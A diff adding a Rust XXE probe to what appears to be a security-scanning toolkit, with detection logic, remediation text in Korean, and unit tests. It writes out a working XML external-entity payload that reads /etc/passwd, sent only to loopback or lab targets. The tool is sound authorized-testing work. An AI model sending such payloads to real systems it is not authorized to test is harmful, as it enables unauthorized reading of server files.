@@ -1,0 +1,547 @@
+//! `xxe_probe` — test an XML-accepting endpoint for XML External Entity (XXE)
+//! injection, IN-BAND only.
+//!
+//! Two parts, mirroring `cors_probe` / `host_header_probe`:
+//!   1. Offline (always): decide whether the captured request actually accepts
+//!      XML (an XML / SOAP `Content-Type`, or a body that starts with an XML
+//!      declaration or a SOAP envelope). Sends nothing.
+//!   2. Active (one or two sends, gated by the capture-not-send fence exactly
+//!      like `cors_probe`): send ONE benign detection payload that defines an
+//!      external entity pointing at a nonexistent local resource and references
+//!      it. If the response reflects the entity-expanded marker or errors with a
+//!      libxml2-style "failed to load external entity", external entities are
+//!      resolved (high). Only on a loopback / lab target, send a second payload
+//!      that reads `/etc/passwd`; if its signature comes back, that is a proven
+//!      in-band file read (critical). No out-of-band / collaborator path: the
+//!      collaborator is not built, so every proof is in-band.
+//!
+//! XXE methodology adapted from Claude-BugHunter (CC-BY-4.0),
+//! github.com/elementalsouls/Claude-BugHunter — our own Rust, their checklist:
+//! external-entity file read, the in-band reflection channel, and treating a
+//! DOCTYPE-disallowed parser error as the hardened (not-vulnerable) case.
+
+use std::sync::PoisonError;
+use std::time::Duration;
+
+use rever_scope::fence::{is_lab_host, is_loopback_host};
+use rever_tools_api::tool::{BoxFuture, Tool, ToolContext, ToolDef};
+use rever_tools_api::utils::{ToolResult, err, ok};
+use rever_tools_http::{RequestSpec, build_request_spec, send};
+use serde_json::{Value, json};
+
+use crate::args::{text, validate};
+use crate::common::random_nonce;
+use crate::{pretty, schema};
+
+const SEND_TIMEOUT: Duration = Duration::from_secs(15);
+
+/// `/etc/passwd`'s first line signature. A harmless, canonical marker for an
+/// in-band file read on an owned loopback / lab box.
+const PASSWD_SIGS: [&str; 2] = ["root:x:0:0:", "root:*:0:0:"];
+
+/// Error fragments that prove the parser TRIED to resolve an external entity:
+/// libxml2 and friends print one of these when the SYSTEM target cannot be
+/// fetched. Their presence means external entities are enabled.
+const ATTEMPTED_SIGS: [&str; 3] = [
+    "failed to load external entity",
+    "failed to load entity",
+    "error parsing external entity",
+];
+
+/// Error fragments of a HARDENED parser: it rejected the DOCTYPE / DTD outright,
+/// so no external entity is ever resolved. Checked first, so a "disallowed"
+/// message is never mistaken for an attempted load.
+const HARDENED_SIGS: [&str; 7] = [
+    "doctype is disallowed",
+    "doctype is not allowed",
+    "doctypes are not allowed",
+    "doctype is forbidden",
+    "dtd is prohibited",
+    "dtds are not allowed",
+    "external entities are not allowed",
+];
+
+/// Whether the captured endpoint accepts XML. `content_type` is the request's
+/// `Content-Type`; `body` is the request body. Narrow by design: the scan wires
+/// `xxe_probe` only where this returns `true`, so JSON / form / plain endpoints
+/// stay clear and the invariant tests hold.
+pub fn is_xml_endpoint(content_type: Option<&str>, body: Option<&str>) -> bool {
+    if let Some(ct) = content_type {
+        let ct = ct.to_ascii_lowercase();
+        if ct.contains("application/xml")
+            || ct.contains("text/xml")
+            || ct.contains("application/soap+xml")
+            || ct.contains("+xml")
+        {
+            return true;
+        }
+    }
+    body.is_some_and(body_is_xml)
+}
+
+/// Whether a request body is XML / SOAP by its own content: an XML declaration,
+/// a DOCTYPE, or a SOAP envelope element at the start (leading whitespace and a
+/// BOM skipped).
+fn body_is_xml(body: &str) -> bool {
+    let trimmed = body.trim_start_matches(['\u{feff}', ' ', '\t', '\r', '\n']);
+    let lower = trimmed.to_ascii_lowercase();
+    lower.starts_with("<?xml")
+        || lower.starts_with("<!doctype")
+        || lower.starts_with("<soap:envelope")
+        || lower.starts_with("<soapenv:envelope")
+        || lower.starts_with("<env:envelope")
+        || lower.starts_with("<envelope")
+}
+
+/// A benign detection payload: an external entity pointing at a NONEXISTENT
+/// local file whose name carries `marker`, referenced in the body. A vulnerable
+/// parser tries to load it and either reflects the expanded reference or prints
+/// "failed to load external entity …{marker}…"; nothing real is read.
+fn detection_payload(marker: &str) -> String {
+    format!(
+        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n\
+         <!DOCTYPE probe [\n  <!ENTITY {marker} SYSTEM \"file:///nonexistent-{marker}.txt\">\n]>\n\
+         <probe>&{marker};</probe>"
+    )
+}
+
+/// The loopback / lab-only escalation: read `/etc/passwd` through an external
+/// entity. If its signature comes back in the response, that is a proven in-band
+/// file read.
+fn file_read_payload(marker: &str) -> String {
+    format!(
+        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n\
+         <!DOCTYPE probe [\n  <!ENTITY {marker} SYSTEM \"file:///etc/passwd\">\n]>\n\
+         <probe>&{marker};</probe>"
+    )
+}
+
+/// One XXE weakness found for the endpoint. `id` is the finding tag.
+#[derive(Clone, Debug, PartialEq, Eq)]
+struct Issue {
+    id: &'static str,
+    severity: &'static str,
+    /// `true` while only the parser was proven to resolve external entities
+    /// (support confirmed); `false` once data (a file read) was reflected back.
+    candidate: bool,
+    title: String,
+    detail: String,
+}
+
+fn severity_rank(severity: &str) -> u8 {
+    match severity {
+        "critical" => 5,
+        "high" => 4,
+        "medium" => 3,
+        "low" => 2,
+        _ => 1,
+    }
+}
+
+/// Decide what one response proves. `marker` is the unique token the payload
+/// embedded; `file_read` is `true` for the `/etc/passwd` escalation response.
+/// Hardened parser errors win first (not vulnerable), then a file-read
+/// signature (critical), then proof the external entity was resolved (high).
+fn classify(body: &str, marker: &str, file_read: bool) -> Option<Issue> {
+    let lower = body.to_ascii_lowercase();
+    if HARDENED_SIGS.iter().any(|sig| lower.contains(sig)) {
+        return None;
+    }
+    if file_read && PASSWD_SIGS.iter().any(|sig| body.contains(sig)) {
+        return Some(Issue {
+            id: "xxe_file_read",
+            severity: "critical",
+            candidate: false,
+            title: "XXE 로 로컬 파일을 읽어 응답에 그대로 반영됨".to_owned(),
+            detail: "외부 엔티티로 /etc/passwd 를 가리켰더니 그 내용이 응답 본문에 반영되었다. 외부 엔티티가 해석되고 읽은 데이터가 인밴드로 돌아오는 완전한 XXE 파일 읽기다. XML 파서에서 DOCTYPE 와 외부 엔티티 해석을 끈다(libxml2 는 XML_PARSE_NOENT 와 XML_PARSE_DTDLOAD 를 켜지 않는다).".to_owned(),
+        });
+    }
+    if body.contains(marker) || ATTEMPTED_SIGS.iter().any(|sig| lower.contains(sig)) {
+        return Some(Issue {
+            id: "xxe_external_entity",
+            severity: "high",
+            candidate: true,
+            title: "XML 파서가 외부 엔티티를 해석함 (인밴드 XXE)".to_owned(),
+            detail: "존재하지 않는 로컬 파일을 가리키는 외부 엔티티를 보냈더니 응답이 그 참조를 확장했거나 외부 엔티티 로드 실패 오류를 돌려주었다. 외부 엔티티가 켜져 있다는 증거이고 로컬 파일 읽기나 SSRF 로 이어질 수 있다. 소유한 loopback 또는 lab 타겟이면 파일 읽기 페이로드로 확정까지 올라간다. 파서에서 DOCTYPE 와 외부 엔티티 해석을 비활성화한다.".to_owned(),
+        });
+    }
+    None
+}
+
+/// Keep the single strongest issue (one endpoint per call, so dedup by endpoint
+/// collapses to at most one finding): higher severity wins, then a proven file
+/// read beats a support candidate.
+fn strongest(issues: Vec<Issue>) -> Option<Issue> {
+    issues
+        .into_iter()
+        .max_by_key(|issue| (severity_rank(issue.severity), u8::from(!issue.candidate)))
+}
+
+/// Set one request header, replacing any existing value case-insensitively.
+fn set_header(spec: &mut RequestSpec, name: &str, value: &str) {
+    spec.headers
+        .retain(|key, _| !key.eq_ignore_ascii_case(name));
+    spec.headers.insert(name.to_owned(), value.to_owned());
+}
+
+/// Build an XML send variant off `base`: replace the body with `payload`, force
+/// an XML content type, and drop a stale `Content-Length` (the transport sets
+/// the right one from the new body).
+fn xml_variant(base: &RequestSpec, payload: String) -> RequestSpec {
+    let mut variant = base.clone();
+    variant
+        .headers
+        .retain(|key, _| !key.eq_ignore_ascii_case("content-length"));
+    set_header(&mut variant, "Content-Type", "application/xml");
+    variant.body = Some(payload);
+    // An XML body is a write; some servers only accept it on POST.
+    if variant.method.eq_ignore_ascii_case("GET") || variant.method.eq_ignore_ascii_case("HEAD") {
+        variant.method = "POST".to_owned();
+    }
+    variant
+}
+
+/// What one active send found, for the report.
+struct SendView {
+    stage: &'static str,
+    attempted: bool,
+    sent: bool,
+    status: u16,
+    note: String,
+    issue: Option<Issue>,
+}
+
+/// Build `{vulnerable, endpoint, offline, active, findings, findingsCount}` from
+/// the offline XML decision and the active sends.
+fn report(is_xml: bool, content_type: Option<&str>, active: Vec<SendView>) -> Value {
+    let issues: Vec<Issue> = active
+        .iter()
+        .filter_map(|view| view.issue.clone())
+        .collect();
+    let best = strongest(issues);
+    let findings: Vec<Value> = best
+        .iter()
+        .map(|issue| {
+            json!({
+                "tag": issue.id,
+                "severity": issue.severity,
+                "category": "vuln",
+                "status": if issue.candidate { "candidate" } else { "validated" },
+                "title": issue.title,
+                "detail": issue.detail,
+            })
+        })
+        .collect();
+
+    json!({
+        // Top-level boolean so the scan's `probe_fired` records this machine
+        // probe as fired when it found something; false otherwise.
+        "vulnerable": !findings.is_empty(),
+        "endpoint": {
+            "xmlAccepting": is_xml,
+            "contentType": content_type,
+        },
+        "active": active
+            .iter()
+            .map(|view| json!({
+                "stage": view.stage,
+                "attempted": view.attempted,
+                "sent": view.sent,
+                "status": view.status,
+                "note": view.note,
+            }))
+            .collect::<Vec<_>>(),
+        "findings": findings,
+        "findingsCount": findings.len(),
+        "note": if !is_xml {
+            "엔드포인트가 XML 을 받지 않아 XXE 대상이 아니다. 전송하지 않았다.".to_owned()
+        } else if findings.is_empty() {
+            "XXE 징후를 찾지 못했다. 파서가 DOCTYPE 나 외부 엔티티를 거부했거나 반영 채널이 없다.".to_owned()
+        } else {
+            "finding_add 로 기록한다. candidate 는 외부 엔티티 해석이 확인된 상태이고 validated 는 실제 파일 읽기가 인밴드로 반영된 상태다. 아웃오브밴드 유출은 시도하지 않는다(콜라보레이터 미구축).".to_owned()
+        },
+    })
+}
+
+pub struct XxeProbe;
+
+impl Tool for XxeProbe {
+    fn def(&self) -> ToolDef {
+        ToolDef::new(
+            "xxe_probe",
+            "Test an XML-accepting endpoint for XML External Entity (XXE) injection, IN-BAND only (no out-of-band / collaborator path; the collaborator is not built). OFFLINE it confirms the captured request accepts XML (an application/xml, text/xml, application/soap+xml or +xml Content-Type, or a body starting with an XML declaration, a DOCTYPE or a SOAP envelope). It then sends ONE benign detection payload: an external entity pointing at a nonexistent local file, referenced in the body. If the response reflects the entity-expanded marker or errors with a libxml2-style 'failed to load external entity', external entities are resolved (high candidate). Only on a loopback / lab target it sends a second payload that reads /etc/passwd; if the signature comes back, that is a proven in-band file read (critical). Both sends go through the capture-not-send fence like every active probe, so off a loopback / lab target a state-changing request is recorded, not sent. Dedupes by (endpoint) and returns a top-level `vulnerable` boolean. XXE methodology adapted from Claude-BugHunter (CC-BY-4.0).",
+            schema(
+                json!({
+                    "requestId": { "type": "string", "description": "A captured request to an XML / SOAP endpoint (an XML Content-Type, or an XML / SOAP body)" },
+                    "active": { "type": "boolean", "description": "Send the detection payload, plus the file-read escalation on a loopback / lab target (default true); false analyzes the capture only" }
+                }),
+                &["requestId"],
+            ),
+        )
+    }
+
+    fn call<'a>(&'a self, ctx: &'a ToolContext, args: Value) -> BoxFuture<'a, ToolResult> {
+        Box::pin(async move {
+            if let Err(refusal) = validate(&self.def(), &args) {
+                return refusal;
+            }
+            let request_id = text(&args, "requestId").unwrap_or_default().to_owned();
+            let want_active = args.get("active").and_then(Value::as_bool).unwrap_or(true);
+
+            // One lock: read the base spec. Drop it before any send so the store
+            // is not held across awaits.
+            let base = {
+                let store = ctx.traffic.lock().unwrap_or_else(PoisonError::into_inner);
+                match build_request_spec(&store, Some(&request_id), None) {
+                    Ok(spec) => spec,
+                    Err(error) => return err(error),
+                }
+            };
+
+            let content_type = base
+                .headers
+                .iter()
+                .find(|(key, _)| key.eq_ignore_ascii_case("content-type"))
+                .map(|(_, value)| value.clone());
+            let is_xml = is_xml_endpoint(content_type.as_deref(), base.body.as_deref());
+
+            let mut active: Vec<SendView> = Vec::new();
+            if want_active && is_xml {
+                // Detection payload: benign, gated by the fence like cors_probe.
+                let marker = random_nonce();
+                let variant = xml_variant(&base, detection_payload(&marker));
+                let out = send(&variant, SEND_TIMEOUT).await;
+                let sent = out.status != 0 && out.status != 204 && out.error.is_none();
+                let issue = if sent {
+                    classify(&out.body, &marker, false)
+                } else {
+                    None
+                };
+                active.push(SendView {
+                    stage: "detect",
+                    attempted: true,
+                    sent,
+                    status: out.status,
+                    note: out.error.unwrap_or_else(|| {
+                        if sent {
+                            "외부 엔티티 탐지 페이로드 1회 전송".to_owned()
+                        } else {
+                            "전송되지 않음(펜스가 상태 변경 요청을 차단했거나 전송 실패). 오프라인 판정만 했다.".to_owned()
+                        }
+                    }),
+                    issue,
+                });
+
+                // File-read escalation: only on an owned loopback / lab target.
+                if is_loopback_host(&base.url) || is_lab_host(&base.url) {
+                    let marker = random_nonce();
+                    let variant = xml_variant(&base, file_read_payload(&marker));
+                    let out = send(&variant, SEND_TIMEOUT).await;
+                    let sent = out.status != 0 && out.status != 204 && out.error.is_none();
+                    let issue = if sent {
+                        classify(&out.body, &marker, true)
+                    } else {
+                        None
+                    };
+                    active.push(SendView {
+                        stage: "file_read",
+                        attempted: true,
+                        sent,
+                        status: out.status,
+                        note: out.error.unwrap_or_else(|| {
+                            if sent {
+                                "loopback/lab 에서 /etc/passwd 읽기 페이로드 1회 전송".to_owned()
+                            } else {
+                                "전송되지 않음(전송 실패).".to_owned()
+                            }
+                        }),
+                        issue,
+                    });
+                }
+            } else if !is_xml {
+                active.push(SendView {
+                    stage: "offline",
+                    attempted: false,
+                    sent: false,
+                    status: 0,
+                    note: "XML 을 받지 않는 엔드포인트라 전송하지 않았다.".to_owned(),
+                    issue: None,
+                });
+            } else {
+                active.push(SendView {
+                    stage: "offline",
+                    attempted: false,
+                    sent: false,
+                    status: 0,
+                    note: "active=false 라 전송하지 않고 오프라인 판정만 했다.".to_owned(),
+                    issue: None,
+                });
+            }
+
+            ok(pretty(&report(is_xml, content_type.as_deref(), active)))
+        })
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn is_xml_endpoint_matches_xml_and_soap_content_types() {
+        assert!(is_xml_endpoint(Some("application/xml"), None));
+        assert!(is_xml_endpoint(Some("text/xml; charset=utf-8"), None));
+        assert!(is_xml_endpoint(Some("application/soap+xml"), None));
+        assert!(is_xml_endpoint(Some("application/atom+xml"), None));
+        assert!(is_xml_endpoint(Some("APPLICATION/XML"), None));
+    }
+
+    #[test]
+    fn is_xml_endpoint_rejects_json_and_form_content_types() {
+        assert!(!is_xml_endpoint(Some("application/json"), None));
+        assert!(!is_xml_endpoint(
+            Some("application/x-www-form-urlencoded"),
+            None
+        ));
+        assert!(!is_xml_endpoint(Some("text/plain"), None));
+        assert!(!is_xml_endpoint(None, None));
+    }
+
+    #[test]
+    fn is_xml_endpoint_matches_xml_and_soap_bodies_without_a_content_type() {
+        assert!(is_xml_endpoint(None, Some("<?xml version=\"1.0\"?><a/>")));
+        assert!(is_xml_endpoint(
+            None,
+            Some("  \n<soap:Envelope xmlns:soap=\"...\"></soap:Envelope>")
+        ));
+        assert!(is_xml_endpoint(None, Some("<soapenv:Envelope/>")));
+        assert!(is_xml_endpoint(None, Some("<!DOCTYPE foo>")));
+        // A JSON body is not XML.
+        assert!(!is_xml_endpoint(None, Some("{\"a\":1}")));
+        assert!(!is_xml_endpoint(None, Some("a=1&b=2")));
+    }
+
+    #[test]
+    fn detection_payload_defines_and_references_the_marker_entity() {
+        let payload = detection_payload("zabcdz");
+        assert!(payload.contains("<!ENTITY zabcdz SYSTEM"));
+        assert!(payload.contains("file:///nonexistent-zabcdz.txt"));
+        assert!(payload.contains("&zabcdz;"));
+        // Benign: it never names a real file.
+        assert!(!payload.contains("/etc/passwd"));
+    }
+
+    #[test]
+    fn file_read_payload_targets_etc_passwd_through_the_entity() {
+        let payload = file_read_payload("zabcdz");
+        assert!(payload.contains("<!ENTITY zabcdz SYSTEM \"file:///etc/passwd\">"));
+        assert!(payload.contains("&zabcdz;"));
+    }
+
+    #[test]
+    fn classify_reflected_marker_is_high_candidate() {
+        let body = "I/O error: cannot open file:///nonexistent-zabcdz.txt";
+        let issue = classify(body, "zabcdz", false).expect("marker reflected");
+        assert_eq!(issue.id, "xxe_external_entity");
+        assert_eq!(issue.severity, "high");
+        assert!(
+            issue.candidate,
+            "entity support proven, not yet a data read"
+        );
+    }
+
+    #[test]
+    fn classify_failed_to_load_external_entity_error_is_high_candidate() {
+        // libxml2's exact message when it tries and fails to fetch the entity.
+        let body = "warning: failed to load external entity \"file:///x\"";
+        let issue = classify(body, "zmissingz", false).expect("attempted load proven");
+        assert_eq!(issue.id, "xxe_external_entity");
+        assert_eq!(issue.severity, "high");
+        assert!(issue.candidate);
+    }
+
+    #[test]
+    fn classify_passwd_signature_on_file_read_payload_is_critical() {
+        let body = "<probe>root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:</probe>";
+        let issue = classify(body, "zabcdz", true).expect("file read reflected");
+        assert_eq!(issue.id, "xxe_file_read");
+        assert_eq!(issue.severity, "critical");
+        assert!(!issue.candidate, "a reflected file read is validated");
+    }
+
+    #[test]
+    fn classify_passwd_signature_only_counts_on_the_file_read_payload() {
+        // The same content on the detection payload is not a file-read proof; it
+        // still has the entity marker absent and no attempted-load error here.
+        let body = "root:x:0:0:root:/root:/bin/bash";
+        assert_eq!(classify(body, "zabcdz", false), None);
+    }
+
+    #[test]
+    fn classify_hardened_doctype_disallowed_is_not_vulnerable() {
+        // Even if an attempted-load fragment were present, a hardened parser that
+        // rejects the DOCTYPE wins: no external entity was ever resolved.
+        let body = "org.xml.sax.SAXParseException: DOCTYPE is disallowed when the feature is set";
+        assert_eq!(classify(body, "zabcdz", false), None);
+    }
+
+    #[test]
+    fn classify_plain_ok_response_is_not_vulnerable() {
+        assert_eq!(classify("<ok>received</ok>", "zabcdz", false), None);
+    }
+
+    #[test]
+    fn strongest_keeps_critical_file_read_over_high_candidate() {
+        let candidate = classify("failed to load external entity", "zmissingz", false).unwrap();
+        let validated = classify("root:x:0:0:root:/root:/bin/bash", "zabcdz", true).unwrap();
+        let best = strongest(vec![candidate, validated.clone()]).unwrap();
+        assert_eq!(best, validated);
+    }
+
+    #[test]
+    fn report_sets_vulnerable_true_and_counts_one_finding() {
+        let active = vec![SendView {
+            stage: "file_read",
+            attempted: true,
+            sent: true,
+            status: 200,
+            note: String::new(),
+            issue: classify("root:x:0:0:root:/root:/bin/bash", "zabcdz", true),
+        }];
+        let out = report(true, Some("application/xml"), active);
+        assert_eq!(out["vulnerable"], json!(true));
+        assert_eq!(out["findingsCount"], json!(1));
+        assert_eq!(out["findings"][0]["severity"], "critical");
+        assert_eq!(out["findings"][0]["status"], "validated");
+    }
+
+    #[test]
+    fn report_marks_not_vulnerable_when_nothing_proved() {
+        let active = vec![SendView {
+            stage: "detect",
+            attempted: true,
+            sent: true,
+            status: 200,
+            note: String::new(),
+            issue: None,
+        }];
+        let out = report(true, Some("text/xml"), active);
+        assert_eq!(out["vulnerable"], json!(false));
+        assert_eq!(out["findingsCount"], json!(0));
+    }
+
+    #[test]
+    fn report_marks_not_xml_endpoint_as_not_vulnerable() {
+        let active = vec![SendView {
+            stage: "offline",
+            attempted: false,
+            sent: false,
+            status: 0,
+            note: String::new(),
+            issue: None,
+        }];
+        let out = report(false, Some("application/json"), active);
+        assert_eq!(out["vulnerable"], json!(false));
+        assert_eq!(out["endpoint"]["xmlAccepting"], json!(false));
+    }
+}
